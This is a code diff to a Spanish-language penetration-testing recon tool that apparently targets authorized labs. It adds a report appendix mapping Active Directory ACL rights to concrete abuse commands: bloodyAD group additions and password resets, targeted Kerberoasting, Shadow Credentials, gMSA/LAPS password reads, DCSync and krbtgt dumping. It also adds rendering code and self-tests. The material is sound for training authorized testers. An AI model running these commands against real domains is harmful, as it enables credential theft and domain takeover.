@@ -161,7 +161,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.14.1"
+__version__ = "2.15.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -6379,6 +6379,66 @@ def _adcs_esc_ref_lines(all_findings):
     en algún hallazgo; si no, lista vacía (no se renderiza). Puro → testeable sin red."""
     if any(_ADCS_PRESENT_RE.search(t or "") for _s, t in all_findings):
         return list(_ADCS_ESC_REF)
+    return []
+
+
+# Catálogo de referencia de ABUSO DE ACL/DACL (edge → comando concreto). Complementa a la
+# auditoría DINÁMICA de Fase 5d (_surface_acl_abuse/_acl_abuse_cmds), que solo emite el comando
+# cuando DETECTA el derecho sobre un objeto de alto valor con la credencial del run: esta tabla es
+# la referencia ESTÁTICA de TODOS los edges (incluidos los que esa auditoría no cubre todavía —
+# WriteSPN/Kerberoast dirigido, ReadGMSAPassword, ReadLAPSPassword, Shadow Credentials), para que
+# el operador sepa abusar de CUALQUIER arista que le marque BloodHound, no solo de la que palantir
+# detectó. Prefijo común de bloodyAD (se explica en la cabecera del apéndice): va por LDAP/NTLM
+# contra la IP, pass-the-hash con '-p :<hash>'. Placeholders: TÚ = tu cuenta; VÍCTIMA/OBJETO/GRUPO =
+# el objeto controlado; IP/DC/DOM = objetivo. Solo se renderiza si el run detectó AD/LDAP.
+_ACL_ABUSE_REF = [
+    ("GenericAll / FullControl",
+     "Control total del objeto. Grupo → te añades; cuenta → le reseteas la contraseña (o Shadow Creds).",
+     "bloodyAD … add groupMember GRUPO TÚ   ·   (cuenta) bloodyAD … set password VÍCTIMA 'Newp@ss1'"),
+    ("GenericWrite / WriteProperty",
+     "Escribe atributos: SPN falso → Kerberoast dirigido, o msDS-KeyCredentialLink → Shadow Credentials.",
+     "bloodyAD … set object VÍCTIMA servicePrincipalName -v HTTP/x ; impacket-GetUserSPNs -request-user VÍCTIMA DOM/TÚ:PASS ; (luego limpia el SPN)"),
+    ("WriteDacl",
+     "Reescribe la DACL del objeto → te concedes GenericAll y abusas como la fila de arriba.",
+     "bloodyAD … add genericAll OBJETO TÚ"),
+    ("WriteOwner",
+     "Te haces dueño del objeto → ya como dueño te das GenericAll → abusas.",
+     "bloodyAD … set owner OBJETO TÚ ; bloodyAD … add genericAll OBJETO TÚ"),
+    ("Self / AddSelf",
+     "Derecho 'Self' sobre el atributo 'member' de un grupo → te añades tú mismo a ese grupo.",
+     "bloodyAD … add groupMember GRUPO TÚ"),
+    ("ForceChangePassword",
+     "Extended right de reset: le pones la contraseña que quieras a la víctima sin saber la actual.",
+     "bloodyAD … set password VÍCTIMA 'Newp@ss1'   ·   net rpc password VÍCTIMA -U DOM/TÚ%PASS -S DC"),
+    ("AllExtendedRights",
+     "Engloba ForceChangePassword (cuenta) y DS-Replication-Get-Changes* (sobre el dominio → DCSync).",
+     "(cuenta) bloodyAD … set password VÍCTIMA 'Newp@ss1'   ·   (dominio) impacket-secretsdump -just-dc DOM/TÚ:PASS@DC"),
+    ("AddKeyCredentialLink (Shadow Creds)",
+     "Escribes msDS-KeyCredentialLink → PKINIT con tu cert → hash NT. Vale en gMSA/equipo/smart-card (donde el reset no sirve).",
+     "certipy shadow auto -u TÚ@DOM -p PASS -account VÍCTIMA -dc-ip IP"),
+    ("ReadGMSAPassword",
+     "Lees msDS-ManagedPassword de una gMSA → su hash NT directamente (no hay que crackear nada).",
+     "nxc ldap IP -u TÚ -p PASS --gmsa   ·   bloodyAD … get object 'GMSA$' --attr msDS-ManagedPassword"),
+    ("ReadLAPSPassword",
+     "Lees ms-Mcs-AdmPwd (LAPS v1) / msLAPS-Password (v2) → contraseña de admin local del equipo.",
+     "nxc ldap IP -u TÚ -p PASS -M laps   ·   bloodyAD … get object 'EQUIPO$' --attr ms-Mcs-AdmPwd"),
+    ("DS-Replication-Get-Changes[-All] (DCSync)",
+     "Derecho de replicación sobre el dominio → vuelcas TODOS los hashes (krbtgt incluido) sin ser DA.",
+     "impacket-secretsdump -just-dc DOM/TÚ:PASS@DC   (…-just-dc-user krbtgt → Golden Ticket)"),
+    ("Owns (propiedad del objeto)",
+     "El dueño puede reescribir la DACL aunque no tenga ACE explícita → te das GenericAll y sigues.",
+     "bloodyAD … add genericAll OBJETO TÚ"),
+]
+_ACL_ABUSE_PRESENT_RE = re.compile(
+    r"\bLDAP\b|\bKerberos\b|Domain Admins|Enterprise Admins|\bDCSync\b|BloodHound|daclread|"
+    r"GenericAll|WriteDACL|WriteOwner|AllExtendedRights|\bkrbtgt\b|\bgMSA\b|\bLAPS\b", re.I)
+
+
+def _acl_abuse_ref_lines(all_findings):
+    """Catálogo de abuso de ACL/DACL (edge→qué es→comando) SOLO si el run detectó AD/LDAP; si no,
+    [] (no se renderiza, igual que _adcs_esc_ref_lines con AD CS). Puro → testeable sin red."""
+    if any(_ACL_ABUSE_PRESENT_RE.search(t or "") for _s, t in all_findings):
+        return list(_ACL_ABUSE_REF)
     return []
 
 
@@ -16748,6 +16808,22 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
                      f'{_rows_esc}</table></div></details>')
     else:
         adcs_html = ""
+    _acl_ref = _acl_abuse_ref_lines(all_findings)
+    if _acl_ref:
+        _rows_acl = "".join(
+            f'<tr><td><code>{_h(_e)}</code></td><td>{_h(_w)}</td><td><code>{_h(_cmd)}</code></td></tr>'
+            for _e, _w, _cmd in _acl_ref)
+        aclref_html = ('<details id="sec-aclref"><summary>Apéndice · Abuso de ACL/DACL — referencia '
+                       f'<span class="pill">{len(_acl_ref)}</span></summary><div class="body">'
+                       '<p class="miss">Para cada derecho que BloodHound / <code>nxc -M daclread</code> marque sobre un '
+                       'objeto de alto valor, el comando concreto para abusarlo. Prefijo común: '
+                       '<code>bloodyAD --host &lt;DC&gt; -d &lt;DOM&gt; -u &lt;TÚ&gt; -p &lt;PASS&gt;</code> '
+                       '(pass-the-hash: <code>-p :&lt;NThash&gt;</code>). Referencia para el operador, no un hallazgo: '
+                       'solo aparece porque este run detectó AD/LDAP.</p>'
+                       '<table><tr><th>Derecho (edge)</th><th>Qué es / cuándo</th><th>Comando de abuso</th></tr>'
+                       f'{_rows_acl}</table></div></details>')
+    else:
+        aclref_html = ""
 
     _prelim_txt = ((" · preliminar (recon en curso)" if no_fuzz else " · preliminar (fuzzing en curso)")
                    if preliminary else "")
@@ -16801,6 +16877,7 @@ def build_html(ip, services, host, footprints, vulns, domains, web_hits, vhosts,
   {host_html}
   {mitre_html}
   {adcs_html}
+  {aclref_html}
   {method_html}
   <footer>palantir.py v{__version__} · recon guiado por Nmap · uso solo en objetivos autorizados (labs HTB/CPTS)</footer>
 </div>
@@ -16971,6 +17048,18 @@ def build_markdown(ip, services, host, footprints, vulns, domains, web_hits, vho
               "| ESC | Qué es |", "|---|---|"]
         for _c, _d in _esc_ref:
             L.append(f"| `{_c}` | {_md_esc(_d)} |")
+        L.append("")
+
+    _acl_ref = _acl_abuse_ref_lines(all_findings)
+    if _acl_ref:
+        L += ["## Apéndice · Abuso de ACL/DACL — referencia", "",
+              "_Para cada derecho que BloodHound / `nxc -M daclread` marque sobre un objeto de alto valor, el "
+              "comando concreto para abusarlo. Prefijo común: `bloodyAD --host <DC> -d <DOM> -u <TÚ> -p <PASS>` "
+              "(pass-the-hash: `-p :<NThash>`). Referencia para el operador, no un hallazgo: solo aparece porque "
+              "este run detectó AD/LDAP._", "",
+              "| Derecho (edge) | Qué es / cuándo | Comando de abuso |", "|---|---|---|"]
+        for _e, _w, _cmd in _acl_ref:
+            L.append(f"| `{_e}` | {_md_esc(_w)} | `{_cmd}` |")
         L.append("")
 
     L += ["## Apéndice · Metodología de severidad", ""]
@@ -25138,6 +25227,26 @@ def selftest():
     assert "referencia ESC1-ESC16" in _md_adcs and "ESC16" in _md_adcs
     assert "sec-adcs" in _html_adcs and "ESC1-ESC16" in _html_adcs
     assert "ESC1-ESC16" not in _md_noadcs   # sin AD CS: el apéndice NO aparece
+
+    # Apéndice abuso de ACL/DACL (P2): gated — vacío sin señal AD/LDAP, catálogo completo con ella.
+    # Complementa la auditoría dinámica (_surface_acl_abuse): referencia estática de TODOS los edges.
+    assert _acl_abuse_ref_lines([("info", "puerto 80 abierto, nada de directorio")]) == []
+    _aclr = _acl_abuse_ref_lines([("critica", "AD (cred svc): GenericAll sobre 'Domain Admins'")])
+    assert len(_aclr) == len(_ACL_ABUSE_REF) and all(len(_row) == 3 for _row in _aclr)   # (edge, qué es, comando)
+    assert any("DCSync" in _e for _e, _w, _c in _aclr) and any("Shadow Creds" in _e for _e, _w, _c in _aclr)
+    assert any("bloodyAD" in _c for _e, _w, _c in _aclr)   # los comandos de abuso son concretos
+    _real_all3 = globals()["_all_findings"]
+    try:
+        globals()["_all_findings"] = lambda *a, **k: [("critica", "LDAP (cred u): DCSync permitido")]
+        _md_acl = build_markdown("10.0.0.8", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+        _html_acl = build_html("10.0.0.8", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+        globals()["_all_findings"] = lambda *a, **k: [("info", "solo un puerto 80, sin directorio")]
+        _md_noacl = build_markdown("10.0.0.9", _svc_fx, {}, [], [], ["corp.local"], {}, [], None, "x")
+    finally:
+        globals()["_all_findings"] = _real_all3
+    assert "Abuso de ACL/DACL — referencia" in _md_acl and "ReadGMSAPassword" in _md_acl
+    assert "sec-aclref" in _html_acl and "bloodyAD" in _html_acl
+    assert "Abuso de ACL/DACL" not in _md_noacl   # sin AD/LDAP: el apéndice NO aparece
 
     # Nota de revisión manual + vulners NSE en la metodología (Reconnoitre: el recon es el principio).
     assert any("vulners" in _ln and "manual" in _ln.lower() for _ln in _SEVERITY_METHOD_LINES)
